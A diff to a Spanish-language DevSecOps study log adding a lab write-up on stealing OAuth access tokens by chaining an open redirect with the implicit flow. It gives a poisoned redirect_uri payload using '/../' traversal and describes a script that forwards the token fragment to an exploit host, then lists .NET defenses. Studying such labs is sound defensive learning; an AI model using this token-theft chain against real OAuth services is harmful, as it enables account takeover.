@@ -1,6 +1,6 @@
 # Bitácora de Aprendizaje — DevSecOps Lab
 
-## 📍 Estado actual (actualizado: 2026-11-21)
+## 📍 Estado actual (actualizado: 2026-11-22)
 - **Módulo en curso:** OAuth 2.0 ▶️ → siguiente: **XSS**
 - **Último lab:** OAuth account hijacking via redirect_uri (21-11)
 - **Progreso Fase 1:** SQLi ✅ · Access Control ✅ · Authentication ✅ · JWT ✅ · OAuth ▶️ · XSS · CSRF · SSRF · XXE
@@ -1252,3 +1252,33 @@ Completados los labs de SQLi que la plataforma no tenía marcados (WHERE/hidden 
   donde diga el atacante.
 - **Defensa (.NET):** **allowlist estricta de redirect_uri** (comparación exacta, no "empieza por"); el
   OAuth server solo redirige a URIs pre-registradas. Nunca aceptar un redirect_uri arbitrario del request.
+
+### 2026-11-22 (domingo) — OAuth 2.0
+
+### Lab: Stealing OAuth access tokens via an open redirect ✅ (Practitioner)
+- **El bug — cadena de dos primitivas:** (1) open redirect en la app cliente (`/post/next?path=`) + (2)
+  implicit flow (`response_type=token`), que devuelve el token en el **#fragmento**. Encadenadas = robo del
+  access token del admin.
+- **El ataque:**
+  1. Confirmo el open redirect: `/post/next?path=https://exploit/` → 302 fuera del sitio.
+  2. `redirect_uri` envenenado: `https://CLIENT/oauth-callback/../post/next?path=https://exploit/exploit`.
+     El OAuth server valida que empieza por `/oauth-callback` (pasa), pero el navegador normaliza
+     `/oauth-callback/../post/next` → `/post/next` (open redirect) → rebota a mi exploit con el token pegado.
+  3. Exploit con JS de doble función: 1ª visita (sin #) → lanza el flujo OAuth; vuelta (con
+     `#access_token=...`) → `location='/?'+hash` → el token cae en mi Access log como query.
+  4. Deliver to victim → token del admin (user-agent `(Victim)`) en el log.
+  5. Replico ese Bearer contra `GET /me` (userinfo) → perfil del admin → apikey.
+- **Botín:** `sub=administrator`, apikey `7hy9Q1qDM9RpZ1kU6U4MCfQzYMGKn3Ta` → submit → resuelto.
+- **Conceptos clave:**
+  - El **fragmento `#`** sobrevive a las redirecciones pero NO se envía al servidor → hace falta JS para
+    capturarlo (de ahí el script).
+  - Un **Bearer token es "al portador"**: quien lo tiene, es. Robarlo = ser el admin sin contraseña.
+  - **Encadenar primitivas:** un open redirect solo es poca cosa; + implicit flow = robo de cuenta.
+- **Meta (lección de método):** pregunté "¿cómo llega la gente a estas conclusiones?" → no es probar todo a
+  ciegas: modelo mental del flujo + catálogo de clases conocidas + encadenar + reps. Extraer el "patrón
+  madre" cada lab ES construir ese catálogo.
+- **Defensa (.NET):**
+  - **No usar implicit flow** → authorization code + PKCE (el token no viaja por el navegador).
+  - **Validación EXACTA del `redirect_uri`** (allowlist completa, no "empieza por"; normalizar antes de
+    comparar para matar el `/../`).
+  - Eliminar open redirects: no redirigir a URLs arbitrarias sacadas de un parámetro.
